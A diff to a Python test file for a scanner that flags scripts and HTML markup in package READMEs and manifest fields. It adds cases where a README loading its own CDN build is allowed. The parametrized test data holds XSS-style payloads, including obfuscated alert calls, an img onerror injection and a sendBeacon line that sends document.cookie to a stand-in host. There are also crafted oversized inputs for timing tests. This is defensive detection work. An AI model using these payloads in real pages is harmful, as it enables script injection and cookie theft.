@@ -171,6 +171,49 @@ def test_documentation_is_not_markup(text: str) -> None:
     assert markup_findings({}, {**packed(description="kx"), "README.md": text.encode()}) == []
 
 
+OWN = '<script src="https://cdn.jsdelivr.net/npm/kx@8.6.0/kx.full.js"></script>\n'
+USAGE = (
+    "<script>\n  const p = new Kx('#p', { src: 'a.opus' });\n  p.on('end', () => 1);\n</script>\n"
+)
+
+
+def readme_findings(text: str, name: str = "README.md") -> list[str]:
+    return markup_findings({}, {**packed(), name: text.encode()})
+
+
+def test_a_readme_showing_its_own_browser_build_is_not_markup() -> None:
+    """`qplayjs@8.6.0`: its usage written as plain HTML instead of a fenced block."""
+    assert readme_findings(f"# kx\n\n{OWN}{USAGE}") == []
+    assert (
+        readme_findings(f"# kx\n\n{OWN.replace('cdn.jsdelivr.net/npm', 'unpkg.com')}{USAGE}") == []
+    )
+    # the script alone, or beside another package's build, is still markup
+    assert readme_findings(f"# kx\n\n{USAGE}") == ["README.md"]
+    assert readme_findings(f"# kx\n\n{OWN.replace('kx@', 'kx-other@')}{USAGE}") == ["README.md"]
+    assert readme_findings(f"# kx\n\n{OWN.replace('cdn.', 'cdn.example.')}{USAGE}") == ["README.md"]
+    # an HTML readme is a page of its own; a manifest field has no use for either
+    assert readme_findings(OWN + USAGE, "README.html") == ["README.html"]
+    assert markup_findings({}, packed(description=OWN + USAGE)) == ["package.json:description"]
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        BEACON,
+        "fetch('https://probe.example.invalid/x')",
+        "alert(1)",
+        "top['al' + 'ert'](1)",
+        "\\u0061lert(1)",
+        "navigator.sendBeacon('https://probe.example.invalid/', document.cookie)",
+        "location = 'https://probe.example.invalid/'",
+        "document.write(document.title)",
+    ],
+)
+def test_loading_its_own_build_excuses_no_probe(body: str) -> None:
+    assert readme_findings(f"{OWN}{USAGE}<script>{body}</script>\n") == ["README.md"]
+    assert readme_findings(f'{OWN}{USAGE}<img src=x onerror="{BEACON}">\n') == ["README.md"]
+
+
 def test_a_script_source_counts_in_manifest_fields_only() -> None:
     text = '<script src="https://probe.example.invalid/x.js"></script>'
     assert markup(text) is not None and markup(text, readme=True) is None
@@ -288,11 +331,14 @@ CRAFTED = 400 * 1024
         "<img " + " onaaaa" * (CRAFTED // 7) + " script:",
         "<a" + " on" + "a" * CRAFTED + " script:",
         '<script x="' * (CRAFTED // 11),
+        (OWN + USAGE) * (CRAFTED // len(OWN + USAGE)),
+        "<script" + " " * CRAFTED,
+        OWN + "<script>" + "document " * (CRAFTED // 9) + "</script>",
     ],
 )
 def test_crafted_text_is_read_in_linear_time(text: str) -> None:
     start = time.monotonic()
-    markup(without_code(text), readme=True)
+    markup(without_code(text), readme=True, package="kx")
     markup(text)
     assert time.monotonic() - start < 3.0
 
